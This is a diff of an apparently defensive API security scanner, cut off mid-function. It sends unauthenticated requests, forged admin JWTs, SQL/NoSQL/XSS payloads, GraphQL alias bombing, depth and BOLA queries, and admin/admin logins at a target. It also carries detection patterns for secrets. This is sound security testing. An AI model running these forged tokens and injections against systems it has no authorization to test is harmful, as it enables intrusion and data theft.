-    if (headers['Authorization']) {
-      const noAuthHeaders = { ...headers };
+    // TEST 1: Access without authentication
+    try {
+      const noAuthHeaders = { ...authHeaders };
       delete noAuthHeaders['Authorization'];
+      delete noAuthHeaders['authorization'];
 
-      for (const endpoint of testEndpoints.slice(0, 2)) {
+      const start = Date.now();
+      const { response, body, responseTimeMs } = await makeHttpRequest(testUrl, {
+        method: 'GET',
+        headers: {
+          'User-Agent': 'APISecurityScanner/2.0',
+          'Accept': 'application/json',
+          ...noAuthHeaders
+        },
+        timeout: 5000
+      });
+      requestsMade++;
+      const responseTime = Date.now() - start;
+
+      if (response.status === 200 && body.length > 20) {
+        results.push({
+          vulnerabilityType: 'broken-authentication',
+          endpoint,
+          method: 'GET',
+          severity: 'high',
+          evidence: {
+            requestUrl: testUrl,
+            requestHeaders: { ...noAuthHeaders, Authorization: '[REMOVED]' },
+            responseStatus: response.status,
+            responseBody: body.substring(0, 300),
+            responseTime,
+            authTestType: 'no-auth-required'
+          },
+          description: `Endpoint accessible without authentication: ${endpoint}. Protected resources should require valid credentials.`,
+          remediation: 'Implement proper authentication middleware for all protected endpoints. Use JWT/session validation on every request.',
+          owaspCategory: 'API02:2023 - Broken Authentication',
+          cvssScore: 7.5
+        });
+      }
+
+      await delay(50);
+    } catch (error) {
+      console.log(`[Auth Test] No-auth test failed for ${endpoint}`);
+    }
+
+    if (requestsMade >= maxRequests) break;
+
+    // TEST 2: JWT None Algorithm Attack
+    try {
+      // Create a fake JWT with "none" algorithm
+      const header = btoa(JSON.stringify({ alg: 'none', typ: 'JWT' }));
+      const payload = btoa(JSON.stringify({ 
+        sub: 'admin', 
+        role: 'admin', 
+        isAdmin: true,
+        iat: Math.floor(Date.now() / 1000),
+        exp: Math.floor(Date.now() / 1000) + 3600
+      }));
+      const fakeToken = `${header}.${payload}.`;
+
+      const start = Date.now();
+      const { response, body, responseTimeMs } = await makeHttpRequest(testUrl, {
+        method: 'GET',
+        headers: {
+          'User-Agent': 'APISecurityScanner/2.0',
+          'Accept': 'application/json',
+          'Authorization': `Bearer ${fakeToken}`
+        },
+        timeout: 5000
+      });
+      requestsMade++;
+      const responseTime = Date.now() - start;
+
+      if (response.status === 200 && body.length > 20) {
+        results.push({
+          vulnerabilityType: 'jwt-none-algorithm',
+          endpoint,
+          method: 'GET',
+          severity: 'critical',
+          evidence: {
+            requestUrl: testUrl,
+            requestHeaders: { Authorization: `Bearer ${fakeToken.substring(0, 50)}...` },
+            responseStatus: response.status,
+            responseBody: body.substring(0, 300),
+            responseTime,
+            fakeTokenType: 'none-algorithm'
+          },
+          description: 'Server accepts JWT tokens with "none" algorithm, allowing token forgery and privilege escalation.',
+          remediation: 'Explicitly reject "none" algorithm in JWT validation. Use a whitelist of allowed algorithms (HS256, RS256).',
+          owaspCategory: 'API02:2023 - Broken Authentication',
+          cvssScore: 9.8
+        });
+      }
+
+      await delay(50);
+    } catch (error) {
+      console.log(`[Auth Test] JWT none algorithm test failed for ${endpoint}`);
+    }
+
+    if (requestsMade >= maxRequests) break;
+
+    // TEST 3: Algorithm Confusion Attack (RS256 -> HS256)
+    try {
+      // Create a fake token that tries to exploit algorithm confusion
+      const header = btoa(JSON.stringify({ alg: 'HS256', typ: 'JWT' }));
+      const payload = btoa(JSON.stringify({ 
+        sub: 'admin', 
+        role: 'admin', 
+        isAdmin: true,
+        iat: Math.floor(Date.now() / 1000)
+      }));
+      // Sign with a weak/common secret
+      const signature = btoa('secret');
+      const confusedToken = `${header}.${payload}.${signature}`;
+
+      const start = Date.now();
+      const { response, body, responseTimeMs } = await makeHttpRequest(testUrl, {
+        method: 'GET',
+        headers: {
+          'User-Agent': 'APISecurityScanner/2.0',
+          'Accept': 'application/json',
+          'Authorization': `Bearer ${confusedToken}`
+        },
+        timeout: 5000
+      });
+      requestsMade++;
+      const responseTime = Date.now() - start;
+
+      if (response.status === 200 && body.length > 20) {
+        results.push({
+          vulnerabilityType: 'jwt-algorithm-confusion',
+          endpoint,
+          method: 'GET',
+          severity: 'critical',
+          evidence: {
+            requestUrl: testUrl,
+            requestHeaders: { Authorization: `Bearer ${confusedToken.substring(0, 50)}...` },
+            responseStatus: response.status,
+            responseBody: body.substring(0, 300),
+            responseTime,
+            attackType: 'algorithm-confusion-RS256-to-HS256'
+          },
+          description: 'Server may be vulnerable to JWT algorithm confusion attack. An attacker can forge tokens by changing the algorithm from RS256 to HS256.',
+          remediation: 'Explicitly verify the expected algorithm for each JWT. Never use the algorithm specified in the token header without validation.',
+          owaspCategory: 'API02:2023 - Broken Authentication',
+          cvssScore: 9.8
+        });
+      }
+
+      await delay(50);
+    } catch (error) {
+      console.log(`[Auth Test] Algorithm confusion test failed for ${endpoint}`);
+    }
+  }
+
+  console.log(`[Auth Test] Found ${results.length} authentication issues`);
+  return results;
+}
+
+// ============================================================================
+// Injection Testing Implementation
+// ============================================================================
+
+async function testInjection(
+  baseUrl: string,
+  endpoints: string[],
+  authHeaders: Record<string, string>,
+  maxRequests: number = 80
+): Promise<APIScanResult[]> {
+  const results: APIScanResult[] = [];
+  const cleanBaseUrl = baseUrl.replace(/\/$/, '');
+  let requestsMade = 0;
+
+  const testEndpoints = endpoints.length > 0 ? endpoints : COMMON_ENDPOINTS.slice(0, 3);
+
+  console.log(`[Injection Test] Running SQLi, NoSQL, XSS, Command Injection tests on ${testEndpoints.length} endpoints`);
+
+  for (const endpoint of testEndpoints) {
+    if (requestsMade >= maxRequests) break;
+
+    const baseEndpointUrl = `${cleanBaseUrl}${endpoint}`;
+
+    // ================================================================
+    // SQL Injection Tests
+    // ================================================================
+    console.log(`[Injection Test] Running SQL injection tests on ${endpoint}`);
+    
+    for (const payload of SQL_INJECTION_PAYLOADS.slice(0, 8)) {
+      if (requestsMade >= maxRequests) break;
+
+      // Test via query parameter
+      const injectUrls = [
+        `${baseEndpointUrl}?id=${encodeURIComponent(payload)}`,
+        `${baseEndpointUrl}?search=${encodeURIComponent(payload)}`,
+        `${baseEndpointUrl}?q=${encodeURIComponent(payload)}`,
+        `${baseEndpointUrl}?filter=${encodeURIComponent(payload)}`
+      ];
+
+      for (const injectUrl of injectUrls) {
         if (requestsMade >= maxRequests) break;
 
         try {
-          const response = await fetch(endpoint.url, {
+          const start = Date.now();
+          const { response, body, responseTimeMs } = await makeHttpRequest(injectUrl, {
             method: 'GET',
-            headers: noAuthHeaders,
-            signal: AbortSignal.timeout(5000)
+            headers: {
+              'User-Agent': 'APISecurityScanner/2.0',
+              'Accept': 'application/json, text/html',
+              ...authHeaders
+            },
+            timeout: 8000 // Longer timeout for time-based detection
           });
           requestsMade++;
+          const responseTime = Date.now() - start;
 
-          // If endpoint works without auth when it shouldn't
-          if (response.status === 200) {
-            findings.push({
-              id: this.generateId(),
-              title: 'Broken Authentication - No Auth Required',
-              severity: endpoint.authRequired ? 'high' : 'low',
-              category: 'authentication',
-              description: `Endpoint accessible without authentication: ${endpoint.url}`,
-              evidence: `Status: ${response.status} without Authorization header`,
-              remediation: 'Implement proper authentication middleware for protected endpoints',
-              request: { method: 'GET', url: endpoint.url, headers: noAuthHeaders },
-              response: { status: response.status }
-            });
-          }
-        } catch {
-          // Request failed
-        }
-      }
-    }
-
-    // === Rate Limiting Detection ===
-    if (testEndpoints.length > 0) {
-      const testEndpoint = testEndpoints[0];
-      const rapidRequests = 20;
-      const responses: number[] = [];
-
-      for (let i = 0; i < rapidRequests && requestsMade < maxRequests; i++) {
-        try {
-          const response = await fetch(testEndpoint.url, {
-            method: 'GET',
-            headers,
-            signal: AbortSignal.timeout(3000)
-          });
-          requestsMade++;
-          responses.push(response.status);
-        } catch {
-          responses.push(0);
-        }
-      }
-
-      // If no 429 responses after rapid requests, likely no rate limiting
-      const hasRateLimiting = responses.some(r => r === 429);
-      
-      if (!hasRateLimiting && responses.filter(r => r === 200).length > 15) {
-        findings.push({
-          id: this.generateId(),
-          title: 'Missing Rate Limiting',
-          severity: 'medium',
-          category: 'denial-of-service',
-          description: `No rate limiting detected after ${rapidRequests} rapid requests`,
-          evidence: `Responses: ${responses.join(',')}`,
-          remediation: 'Implement rate limiting to prevent brute force attacks and DoS',
-          request: { method: 'GET', url: testEndpoint.url, headers }
-        });
-      }
-    }
-
-    // === Excessive Data Exposure ===
-    for (const endpoint of testEndpoints.slice(0, 2)) {
-      if (requestsMade >= maxRequests) break;
-
-      try {
-        const response = await fetch(endpoint.url, {
-          method: 'GET',
-          headers: { ...headers, 'Accept': 'application/json' },
-          signal: AbortSignal.timeout(5000)
-        });
-        requestsMade++;
-
-        if (response.status === 200) {
-          const body = await response.text();
-          
-          // Check for sensitive fields in response
-          const sensitivePatterns = [
-            /password/i, /secret/i, /token/i, /api_key/i, /apikey/i,
-            /credit_card|cc_number|cvv/i, /ssn|social_security/i,
-            /private_key/i, /authorization/i, /session_id/i
+          // SQL Error patterns
+          const sqlErrorPatterns = [
+            /sql syntax/i,
+            /mysql/i,
+            /postgresql/i,
+            /oracle/i,
+            /sqlite/i,
+            /unclosed quotation/i,
+            /quoted string/i,
+            /mysql_fetch/i,
+            /ORA-/i,
+            /PLS-/i,
+            /SQLSTATE/,
+            /syntax error.*sql/i,
+            /unexpected token/i,
+            /unrecognized token/i,
+            /warning: mysql/i,
+            /postgresql.*error/i,
+            /microsoft.*odbc/i,
+            /sqlite3.*error/i,
+            /postgres.*error/i
           ];
 
-          const matchedFields: string[] = [];
-          for (const pattern of sensitivePatterns) {
+          // Check for SQL errors in response
+          for (const pattern of sqlErrorPatterns) {
             if (pattern.test(body)) {
-              matchedFields.push(pattern.source.replace('/i', '').replace(/\//g, ''));
+              results.push({
+                vulnerabilityType: 'sql-injection',
+                endpoint,
+                method: 'GET',
+                severity: 'critical',
+                evidence: {
+                  requestUrl: injectUrl,
+                  requestHeaders: authHeaders,
+                  responseStatus: response.status,
+                  responseBody: body.substring(0, 500),
+                  responseTime,
+                  payload: payload.substring(0, 100),
+                  errorPattern: pattern.source
+                },
+                description: `SQL injection vulnerability detected. The application returns database errors indicating unsanitized input is being processed.`,
+                remediation: 'Use parameterized queries or prepared statements. Implement input validation and output encoding. Use ORM with proper escaping.',
+                owaspCategory: 'API08:2023 - Security Misconfiguration',
+                cvssScore: 9.8
+              });
+              break;
             }
           }
 
-          if (matchedFields.length > 0) {
-            findings.push({
-              id: this.generateId(),
-              title: 'Excessive Data Exposure',
-              severity: 'high',
-              category: 'data-exposure',
-              description: `API response contains potentially sensitive fields: ${matchedFields.join(', ')}`,
-              evidence: `Matched patterns: ${matchedFields.join(', ')}`,
-              remediation: 'Filter API responses to only include necessary fields. Use DTOs or projection.',
-              request: { method: 'GET', url: endpoint.url, headers },
-              response: { status: response.status, body: body.substring(0, 500) }
+          // Time-based SQLi detection (for SLEEP/BENCHMARK payloads)
+          if ((payload.includes('SLEEP') || payload.includes('sleep') || payload.includes('BENCHMARK')) && responseTimeMs > 4000) {
+            results.push({
+              vulnerabilityType: 'time-based-sql-injection',
+              endpoint,
+              method: 'GET',
+              severity: 'critical',
+              evidence: {
+                requestUrl: injectUrl,
+                requestHeaders: authHeaders,
+                responseStatus: response.status,
+                responseBody: '(time-based detection)',
+                responseTime,
+                payload: payload.substring(0, 100)
+              },
+              description: `Possible time-based SQL injection detected. Response took ${responseTimeMs}ms (threshold: 4000ms), indicating the payload may have executed a SLEEP/delay command.`,
+              remediation: 'Use parameterized queries. Implement query execution timeouts. Validate and sanitize all user input.',
+              owaspCategory: 'API08:2023 - Security Misconfiguration',
+              cvssScore: 8.5
             });
           }
 
-          // Check for large responses that might indicate over-fetching
-          if (body.length > 10000) {
-            findings.push({
-              id: this.generateId(),
-              title: 'Potential Over-Fetching of Data',
-              severity: 'low',
-              category: 'performance',
-              description: `Large API response (${body.length} bytes). Consider pagination or field filtering.`,
-              remediation: 'Implement pagination and field selection to reduce response size'
-            });
+          // Boolean-based detection (different responses)
+          if (payload.includes("' OR '1'='1") && response.status === 200 && body.length > 100) {
+            // Compare with normal request
+            try {
+              const { response: normalResp, body: normalBody } = await makeHttpRequest(
+                `${baseEndpointUrl}?id=1`,
+                { method: 'GET', headers: authHeaders, timeout: 5000 }
+              );
+              
+              if (normalResp.status !== response.status || body.length !== normalBody.length) {
+                // Different response might indicate injection worked
+                if (!results.find(r => r.evidence.payload === payload)) {
+                  results.push({
+                    vulnerabilityType: 'boolean-sql-injection',
+                    endpoint,
+                    method: 'GET',
+                    severity: 'high',
+                    evidence: {
+                      requestUrl: injectUrl,
+                      requestHeaders: authHeaders,
+                      responseStatus: response.status,
+                      responseBody: body.substring(0, 400),
+                      responseTime,
+                      payload: payload.substring(0, 100),
+                      normalResponseStatus: normalResp.status,
+                      normalResponseBodyLength: normalBody.length
+                    },
+                    description: 'Possible boolean-based SQL injection. Application responds differently to malicious input compared to normal input.',
+                    remediation: 'Use parameterized queries. Implement consistent error handling that does not reveal SQL state.',
+                    owaspCategory: 'API08:2023 - Security Misconfiguration',
+                    cvssScore: 7.5
+                  });
+                }
+              }
+            } catch {
+              // Normal request failed, continue
+            }
           }
+
+          await delay(50);
+        } catch (error) {
+          // Request failed
         }
-      } catch {
+      }
+    }
+
+    // ================================================================
+    // NoSQL Injection Tests
+    // ================================================================
+    console.log(`[Injection Test] Running NoSQL injection tests on ${endpoint}`);
+
+    for (const payload of NOSQL_INJECTION_PAYLOADS) {
+      if (requestsMade >= maxRequests) break;
+
+      const injectUrl = `${baseEndpointUrl}?q=${encodeURIComponent(payload)}&search=${encodeURIComponent(payload)}`;
+
+      try {
+        const start = Date.now();
+        const { response, body, responseTimeMs } = await makeHttpRequest(injectUrl, {
+          method: 'GET',
+          headers: {
+            'User-Agent': 'APISecurityScanner/2.0',
+            'Accept': 'application/json',
+            'Content-Type': 'application/json',
+            ...authHeaders
+          },
+          timeout: 5000
+        });
+        requestsMade++;
+        const responseTime = Date.now() - start;
+
+        // NoSQL error indicators
+        const nosqlPatterns = [
+          /mongo/i,
+          /mongodb/i,
+          /bson/i,
+          /\$where/i,
+          /\$ne/i,
+          /\$gt/i,
+          /\$regex/i,
+          /cast to object/i,
+          /query not formatted/i,
+          /syntax error.*json/i
+        ];
+
+        const isNosqlVulnerable = 
+          nosqlPatterns.some(p => p.test(body)) ||
+          (response.status === 200 && body.includes('"data":') && JSON.stringify(payload).length < 20);
+
+        if (isNosqlVulnerable || (response.status === 500 && /mongo|bson/i.test(body))) {
+          results.push({
+            vulnerabilityType: 'nosql-injection',
+            endpoint,
+            method: 'GET',
+            severity: 'high',
+            evidence: {
+              requestUrl: injectUrl,
+              requestHeaders: authHeaders,
+              responseStatus: response.status,
+              responseBody: body.substring(0, 400),
+              responseTime,
+              payload: typeof payload === 'string' ? payload : JSON.stringify(payload)
+            },
+            description: 'NoSQL injection vulnerability detected. MongoDB operators are being processed without proper sanitization.',
+            remediation: 'Use strict schema validation. Allowlist only required query operators. Sanitize all user input before passing to NoSQL queries.',
+            owaspCategory: 'API08:2023 - Security Misconfiguration',
+            cvssScore: 8.0
+          });
+        }
+
+        await delay(50);
+      } catch (error) {
         // Request failed
       }
     }
 
-    // === Injection Tests (limited) ===
-    for (const endpoint of testEndpoints.slice(0, 1)) {
+    // Also test NoSQL injection via POST body
+    for (const payload of NOSQL_INJECTION_PAYLOADS.slice(0, 3)) {
       if (requestsMade >= maxRequests) break;
 
-      // SQL Injection test
-      const sqliPayloads = INJECTION_PAYLOADS.find(p => p.category === 'sql')?.payloads?.slice(0, 3) || [];
-      
-      for (const payload of sqliPayloads) {
-        if (requestsMade >= maxRequests) break;
-
-        try {
-          const injectUrl = `${endpoint.url}?id=${encodeURIComponent(payload)}`;
-          const response = await fetch(injectUrl, {
-            method: 'GET',
-            headers,
-            signal: AbortSignal.timeout(5000)
-          });
-          requestsMade++;
-
-          const body = await response.text();
-          
-          // Look for SQL error messages
-          const sqlErrors = [
-            /sql syntax/i, /mysql/i, /postgresql/i, /oracle/i,
-            /sqlite/i, /unclosed quotation/i, /quoted string/i,
-            /mysql_fetch/i, /ORA-/i, /PLS-/i, /SQLSTATE/
-          ];
-
-          for (const errorPattern of sqlErrors) {
-            if (errorPattern.test(body)) {
-              findings.push({
-                id: this.generateId(),
-                title: 'SQL Injection Detected',
-                severity: 'critical',
-                category: 'injection',
-                description: `SQL injection vulnerability detected in ${endpoint.url}`,
-                evidence: `Payload: ${payload}, Error pattern: ${errorPattern.source}`,
-                remediation: 'Use parameterized queries or prepared statements',
-                request: { method: 'GET', url: injectUrl, headers },
-                response: { status: response.status, body: body.substring(0, 500) }
-              });
-              break;
-            }
-          }
-        } catch {
-          // Request failed
-        }
-      }
-
-      // XSS test
-      const xssPayloads = INJECTION_PAYLOADS.find(p => p.category === 'xss')?.payloads?.slice(0, 2) || [];
-      
-      for (const payload of xssPayloads) {
-        if (requestsMade >= maxRequests) break;
-
-        try {
-          const injectUrl = `${endpoint.url}?search=${encodeURIComponent(payload)}`;
-          const response = await fetch(injectUrl, {
-            method: 'GET',
-            headers,
-            signal: AbortSignal.timeout(5000)
-          });
-          requestsMade++;
-
-          const body = await response.text();
-          
-          if (body.includes(payload) || body.includes('<script>alert(1)</script>')) {
-            findings.push({
-              id: this.generateId(),
-              title: 'Cross-Site Scripting (XSS)',
-              severity: 'high',
-              category: 'xss',
-              description: `XSS vulnerability detected in ${endpoint.url}. Reflected payload in response.`,
-              evidence: `Payload reflected in response`,
-              remediation: 'Encode output and use Content-Security-Policy headers',
-              request: { method: 'GET', url: injectUrl, headers },
-              response: { status: response.status, body: body.substring(0, 300) }
-            });
-          }
-        } catch {
-          // Request failed
-        }
-      }
-    }
-
-    return { findings, newEndpoints, requestsMade };
-  }
-
-  // =========================================================================
-  // GraphQL Testing Methods
-  // =========================================================================
-
-  /**
-   * Runs GraphQL-specific security tests
-   */
-  private async runGraphQLTests(
-    baseUrl: string,
-    headers: Record<string, string>,
-    maxRequests: number
-  ): Promise<{ findings: VulnerabilityFinding[]; graphqlEndpoints: DiscoveredEndpoint[]; requestsMade: number }> {
-    const findings: VulnerabilityFinding[] = [];
-    const graphqlEndpoints: DiscoveredEndpoint[] = [];
-    let requestsMade = 0;
-
-    const cleanUrl = baseUrl.replace(/\/$/, '');
-    
-    // GraphQL endpoints to test
-    const potentialGraphqlEndpoints = [
-      `${cleanUrl}/graphql`,
-      `${cleanUrl}/api/graphql`,
-      `${cleanUrl}/graphiql`,
-      `${cleanUrl}/playground`
-    ];
-
-    for (const gqlUrl of potentialGraphqlEndpoints) {
-      if (requestsMade >= maxRequests) break;
-
-      // === Introspection Query Test ===
       try {
-        const introspectionQuery = `
-          query IntrospectionQuery {
-            __schema {
-              queryType { name }
-              mutationType { name }
-              subscriptionType { name }
-              types {
-                name
-                kind
-                description
-                fields(includeDeprecated: true) {
-                  name
-                  description
-                  args {
-                    name
-                    description
-                    type { name kind ofType { name kind } }
-                    defaultValue
-                  }
-                }
-              }
-              directives {
-                name
-                description
-                locations
-                args { name description defaultValue type { name kind ofType { name kind } } }
-              }
-            }
-          }
-        `;
-
-        const response = await fetch(gqlUrl, {
+        const start = Date.now();
+        const { response, body, responseTimeMs } = await makeHttpRequest(baseEndpointUrl, {
           method: 'POST',
-          headers: { ...headers, 'Content-Type': 'application/json' },
-          body: JSON.stringify({ query: introspectionQuery }),
-          signal: AbortSignal.timeout(10000)
+          headers: {
+            'User-Agent': 'APISecurityScanner/2.0',
+            'Accept': 'application/json',
+            'Content-Type': 'application/json',
+            ...authHeaders
+          },
+          body: JSON.stringify({ username: payload, search: payload }),
+          timeout: 5000
         });
         requestsMade++;
+        const responseTime = Date.now() - start;
 
-        if (response.ok) {
-          const result = await response.json();
-          
-          if (result.data?.__schema) {
-            graphqlEndpoints.push({
-              url: gqlUrl,
-              method: 'POST',
-              type: 'graphql',
-              authRequired: false,
-              discoveredBy: 'introspection-success'
-            });
-
-            findings.push({
-              id: this.generateId(),
-              title: 'GraphQL Introspection Enabled',
-              severity: 'medium',
-              category: 'configuration',
-              description: 'GraphQL introspection query is enabled, exposing full schema information',
-              evidence: `Schema types exposed: ${result.data.__schema.types?.length || 0}`,
-              remediation: 'Disable introspection in production by setting introspection: false or using middleware',
-              request: { method: 'POST', url: gqlUrl, headers, body: introspectionQuery },
-              response: { status: response.status, body: JSON.stringify(result).substring(0, 1000) }
-            });
-
-            // Extract schema info for further testing
-            const types = result.data.__schema.types || [];
-            const queryType = result.data.__schema.queryType?.name;
-            
-            // Get field suggestions from errors
-            for (const type of types.slice(0, 10)) {
-              if (type.kind === 'OBJECT' && type.fields) {
-                for (const field of type.fields.slice(0, 5)) {
-                  // Note field names for BOLA testing
-                }
-              }
-            }
-          }
-        }
-      } catch {
-        // Not a GraphQL endpoint or error
-      }
-
-      // === Field Suggestion Test ===
-      if (requestsMade < maxRequests) {
-        try {
-          const invalidFieldQuery = '{ user(id: "1") { invalidFieldNameThatDoesNotExist } }';
-          
-          const response = await fetch(gqlUrl, {
+        if (/mongo|bson|\$ne|\$gt/i.test(body) || response.status === 500) {
+          results.push({
+            vulnerabilityType: 'nosql-injection-post',
+            endpoint,
             method: 'POST',
-            headers: { ...headers, 'Content-Type': 'application/json' },
-            body: JSON.stringify({ query: invalidFieldQuery }),
-            signal: AbortSignal.timeout(5000)
+            severity: 'high',
+            evidence: {
+              requestUrl: baseEndpointUrl,
+              requestHeaders: { ...authHeaders, 'Content-Type': 'application/json' },
+              requestBody: JSON.stringify({ username: '[PAYLOAD]', search: '[PAYLOAD]' }),
+              responseStatus: response.status,
+              responseBody: body.substring(0, 400),
+              responseTime,
+              payload: JSON.stringify(payload)
+            },
+            description: 'NoSQL injection via POST body detected. Malicious operators in request body are processed by the database.',
+            remediation: 'Validate and sanitize all input fields. Use schema validation libraries. Reject requests containing MongoDB operators.',
+            owaspCategory: 'API08:2023 - Security Misconfiguration',
+            cvssScore: 8.0
           });
-          requestsMade++;
-
-          if (response.ok) {
-            const result = await response.json();
-            
-            if (result.errors) {
-              const errorMessage = JSON.stringify(result.errors);
-              
-              // Check if error reveals field names
-              if (/Cannot query field/.test(errorMessage) || /Did you mean/.test(errorMessage)) {
-                findings.push({
-                  id: this.generateId(),
-                  title: 'GraphQL Field Suggestions Enabled',
-                  severity: 'low',
-                  category: 'information-disclosure',
-                  description: 'GraphQL errors reveal field suggestions, aiding enumeration',
-                  evidence: `Error message: ${errorMessage.substring(0, 300)}`,
-                  remediation: 'Customize error messages to not reveal schema information'
-                });
-              }
-            }
-          }
-        } catch {
-          // Request failed
         }
-      }
 
-      // === GraphQL DoS - Depth Limiting ===
-      if (requestsMade < maxRequests) {
-        try {
-          // Create deeply nested query
-          const depth = 20;
-          let deepQuery = '{';
-          let currentLevel = 'a';
-          
-          for (let i = 0; i < depth; i++) {
-            deepQuery += `${currentLevel} { `;
-            currentLevel = String.fromCharCode(currentLevel.charCodeAt(0) + 1);
-          }
-          
-          deepQuery += 'id '.repeat(depth) + '}'.repeat(depth);
-          deepQuery += '}';
-
-          const startTime = Date.now();
-          
-          const response = await fetch(gqlUrl, {
-            method: 'POST',
-            headers: { ...headers, 'Content-Type': 'application/json' },
-            body: JSON.stringify({ query: deepQuery }),
-            signal: AbortSignal.timeout(15000)
-          });
-          requestsMade++;
-
-          const responseTime = Date.now() - startTime;
-          
-          // If deep query succeeds or takes too long, may lack depth limiting
-          if (response.ok && responseTime > 5000) {
-            findings.push({
-              id: this.generateId(),
-              title: 'GraphQL Depth Limiting Not Configured',
-              severity: 'medium',
-              category: 'denial-of-service',
-              description: `Deeply nested query (${depth} levels) took ${responseTime}ms, indicating possible DoS vector`,
-              evidence: `Response time: ${responseTime}ms for depth-${depth} query`,
-              remediation: 'Implement query depth limiting (recommended: 6-10 levels)'
-            });
-          }
-        } catch (error) {
-          // Timeout might indicate lack of depth limiting
-          if ((error as Error).name === 'TimeoutError') {
-            findings.push({
-              id: this.generateId(),
-              title: 'Possible GraphQL DoS via Deep Queries',
-              severity: 'high',
-              category: 'denial-of-service',
-              description: 'Deeply nested query caused timeout, indicating missing depth limits',
-              remediation: 'Implement strict query complexity analysis and depth limiting'
-            });
-          }
-        }
-      }
-
-      // === Alias Bombing Test ===
-      if (requestsMade < maxRequests) {
-        try {
-          // Create query with many aliases
-          const aliasCount = 100;
-          let aliases = '';
-          
-          for (let i = 0; i < aliasCount; i++) {
-            aliases += `alias${i}: user(id: "${i}") { id name email } `;
-          }
-          
-          const aliasQuery = `{ ${aliases} }`;
-
-          const startTime = Date.now();
-          
-          const response = await fetch(gqlUrl, {
-            method: 'POST',
-            headers: { ...headers, 'Content-Type': 'application/json' },
-            body: JSON.stringify({ query: aliasQuery }),
-            signal: AbortSignal.timeout(15000)
-          });
-          requestsMade++;
-
-          const responseTime = Date.now() - startTime;
-          
-          if (response.ok && responseTime > 3000) {
-            findings.push({
-              id: this.generateId(),
-              title: 'GraphQL Alias Bombing Possible',
-              severity: 'medium',
-              category: 'denial-of-service',
-              description: `Query with ${aliasCount} aliases took ${responseTime}ms`,
-              evidence: `Response time: ${responseTime}ms for ${aliasCount} aliases`,
-              remediation: 'Implement alias count limiting and query complexity analysis'
-            });
-          }
-        } catch {
-          // Timeout
-        }
-      }
-
-      // === BOLA (Broken Object Level Authorization) Test ===
-      if (requestsMade < maxRequests) {
-        try {
-          // Try accessing different user IDs
-          const bolaQueries = [
-            '{ user(id: "1") { id email passwordHash apiKey } }',
-            '{ user(id: "2") { id email passwordHash apiKey } }',
-            '{ me { id email passwordHash apiKey isAdmin } }',
-            '{ account(id: "999999") { id balance transactions { amount } } }'
-          ];
-
-          for (const query of bolaQueries.slice(0, 2)) {
-            if (requestsMade >= maxRequests) break;
-
-            const response = await fetch(gqlUrl, {
-              method: 'POST',
-              headers: { ...headers, 'Content-Type': 'application/json' },
-              body: JSON.stringify({ query }),
-              signal: AbortSignal.timeout(5000)
-            });
-            requestsMade++;
-
-            if (response.ok) {
-              const result = await response.json();
-              
-              if (result.data) {
-                const resultStr = JSON.stringify(result.data);
-                
-                // Check for sensitive data exposure
-                if (/password|apiKey|secret|token|balance/i.test(resultStr)) {
-                  findings.push({
-                    id: this.generateId(),
-                    title: 'Potential GraphQL BOLA Vulnerability',
-                    severity: 'high',
-                    category: 'authorization',
-                    description: 'GraphQL query may expose unauthorized data through object ID manipulation',
-                    evidence: `Query returned potentially sensitive data`,
-                    remediation: 'Implement authorization checks at resolver level'
-                  });
-                }
-              }
-            }
-          }
-        } catch {
-          // Request failed
-        }
+        await delay(50);
+      } catch (error) {
+        // Request failed
       }
     }
 
-    return { findings, graphqlEndpoints, requestsMade };
-  }
+    // ================================================================
+    // XSS (Cross-Site Scripting) Tests
+    // ================================================================
+    console.log(`[Injection Test] Running XSS tests on ${endpoint}`);
 
-  // =========================================================================
-  // JWT Testing Methods
-  // =========================================================================
+    for (const payload of XSS_PAYLOADS.slice(0, 6)) {
+      if (requestsMade >= maxRequests) break;
 
-  /**
-   * Runs JWT security tests
-   */
-  private async runJWTTests(
-    baseUrl: string,
-    headers: Record<string, string>,
-    authToken?: string
-  ): Promise<{ findings: VulnerabilityFinding[] }> {
-    const findings: VulnerabilityFinding[] = [];
-
-    if (!authToken) {
-      // Try to extract JWT from login
-      const loginEndpoints = [
-        `${baseUrl}/auth/login`,
-        `${baseUrl}/api/auth/login`,
-        `${baseUrl}/login`,
-        `${baseUrl}/api/login`,
-        `${baseUrl}/token`,
-        `${baseUrl}/api/token`
+      const xssUrls = [
+        `${baseEndpointUrl}?q=${encodeURIComponent(payload)}`,
+        `${baseEndpointUrl}?search=${encodeURIComponent(payload)}`,
+        `${baseEndpointUrl}?name=${encodeURIComponent(payload)}`,
+        `${baseEndpointUrl}?input=${encodeURIComponent(payload)}`
       ];
 
-      for (const loginUrl of loginEndpoints) {
+      for (const xssUrl of xssUrls) {
+        if (requestsMade >= maxRequests) break;
+
         try {
-          const response = await fetch(loginUrl, {
-            method: 'POST',
-            headers: { ...headers, 'Content-Type': 'application/json' },
-            body: JSON.stringify({ username: 'admin', password: 'admin' }),
-            signal: AbortSignal.timeout(5000)
-          });
-
-          if (response.ok) {
-            const result = await response.json();
-            const token = result.token || result.access_token || result.jwt || result.accessToken;
-            
-            if (token && typeof token === 'string') {
-              authToken = token;
-              break;
-            }
-          }
-        } catch {
-          // Login failed
-        }
-      }
-    }
-
-    if (!authToken) {
-      return { findings };
-    }
-
-    // Analyze the token
-    const analysis = this.analyzeToken(authToken);
-    
-    findings.push(...analysis.issues.map(issue => ({
-      id: this.generateId(),
-      title: `JWT Issue: ${issue.issue}`,
-      severity: issue.severity as VulnerabilityFinding['severity'],
-      category: 'jwt-security',
-      description: issue.description,
-      remediation: this.getJwtRemediation(issue.issue),
-      cve: this.getJwtCve(issue.issue),
-      references: [
-        'https://auth0.com/blog/critical-vulnerabilities-in-jwt-libraries/',
-        'https://owasp.org/www-community/vulnerabilities/JWT_Tokens'
-      ]
-    })));
-
-    // Test None algorithm attack
-    try {
-      const parts = authToken.split('.');
-      if (parts.length === 3) {
-        // Decode header
-        const header = JSON.parse(Buffer.from(parts[0], 'base64url').toString());
-        
-        // Create forged token with none algorithm
-        const noneHeader = { ...header, alg: 'none' };
-        const forgedPayload = { ...analysis.payload, admin: true, role: 'admin' };
-        
-        const forgedToken = [
-          Buffer.from(JSON.stringify(noneHeader)).toString('base64url'),
-          Buffer.from(JSON.stringify(forgedPayload)).toString('base64url'),
-          ''
-        ].join('.');
-
-        // Test forged token
-        const testHeaders = { ...headers, 'Authorization': `Bearer ${forgedToken}` };
-        const testUrl = `${baseUrl}/api/me` || `${baseUrl}/me` || `${baseUrl}/api/users/me`;
-        
-        try {
-          const response = await fetch(testUrl, {
+          const start = Date.now();
+          const { response, body, responseTimeMs } = await makeHttpRequest(xssUrl, {
